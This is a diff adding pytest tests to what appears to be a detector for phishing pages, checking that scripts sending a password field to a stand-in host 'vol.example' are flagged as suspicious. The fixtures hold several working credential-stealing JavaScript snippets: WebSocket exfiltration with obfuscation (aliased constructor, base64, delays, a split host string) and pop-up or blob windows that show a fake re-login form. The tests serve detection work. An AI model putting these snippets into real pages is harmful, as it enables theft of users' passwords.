@@ -80,6 +80,54 @@ def test_an_ordinary_form_stays_benign_and_its_trial_is_not_listed_as_traffic():
     assert not any("mesure.example" in str(entry) for entry in result.dom.forms)
 
 
+_SOCKET = "'wss://vol.exam' + 'ple/p'"
+
+
+@pytest.mark.parametrize("script", [
+    f"f.onsubmit = e => {{ e.preventDefault(); const w = new WebSocket({_SOCKET}); w.onopen = () => w.send(f.p.value) }}",
+    f"const w = new WebSocket({_SOCKET}); f.onsubmit = e => {{ e.preventDefault(); if (w.readyState === 1) w.send(f.p.value) }}",
+    f"let w; const go = () => {{ w = new WebSocket({_SOCKET}); w.onclose = () => setTimeout(go, 200) }}; go();"
+    "f.onsubmit = e => { e.preventDefault(); w.send(new Blob([f.p.value])) }",
+    f"const own = WebSocket; f.p.oninput = () => {{ const w = new own({_SOCKET}); w.binaryType = 'arraybuffer';"
+    "w.send(new TextEncoder().encode(f.p.value)) }",
+    f"f.onsubmit = e => {{ e.preventDefault(); const d = f.p.value; setTimeout(() => {{ const w = new WebSocket({_SOCKET});"
+    "w.addEventListener('open', () => w.send(btoa(d))) }, 1500) }",
+], ids=["ouvert à l'envoi", "déjà ouvert", "rouvert, en fichier", "gardé de côté, en octets", "tard, en base64"])
+def test_a_password_sent_through_a_websocket_accuses(script):
+    result = _judge(script)
+    assert ("wss://vol.example/p", "SEND") in _sent(result) and result.verdict == "suspicious"
+
+
+def test_a_password_in_a_websocket_address_accuses_without_being_copied():
+    result = _judge(f"f.onsubmit = e => {{ e.preventDefault(); new WebSocket({_SOCKET} + '?m=' + f.p.value) }}")
+    assert _sent(result) == [("wss://vol.example/p", "GET")] and result.verdict == "suspicious"
+
+
+def test_a_websocket_that_carries_no_password_does_not_accuse():
+    result = _judge("const go = () => { const w = new WebSocket('wss://aide.example/chat'); w.onopen = () => w.send('bonjour');"
+                    "w.onclose = () => setTimeout(go, 100) }; go()")
+    assert _sent(result) == [] and result.verdict == "benign"
+
+
+_AGAIN = "<title>Session</title><p>Reconnectez-vous</p><form id=k method=post><input type=password name=p><button>ok</button></form>"
+
+
+@pytest.mark.parametrize("script", [
+    f"""f.onsubmit = e => {{ e.preventDefault(); const d = open('', 'x', 'width=400,height=400').document; d.write(`{_AGAIN}`); d.close();
+d.getElementById('k').onsubmit = () => {{ d.getElementById('k').action = {_HIDDEN} }} }}""",
+    f"""f.onsubmit = e => {{ e.preventDefault(); open(URL.createObjectURL(new Blob([`{_AGAIN}<script>k.onsubmit = () => {{ k.action = {_HIDDEN} }}</`
++ 'script>'], {{type: 'text/html'}}))) }}""",
+], ids=["écrite", "blob"])
+def test_a_window_opened_by_the_trial_is_tried_too(script):
+    result = _judge(script)
+    assert (_AWAY, "POST") in _sent(result) and result.verdict == "suspicious"
+
+
+def test_a_window_that_asks_for_nothing_does_not_accuse():
+    result = _judge("f.onsubmit = e => { e.preventDefault(); open('/aide') }")
+    assert _sent(result) == [] and result.verdict == "benign"
+
+
 def test_a_page_without_a_password_is_not_tried():
     result = _judge(f"f.onsubmit = () => {{ f.action = {_HIDDEN} }}", fields="<input name=q>")
     assert _sent(result) == [] and result.verdict == "benign"
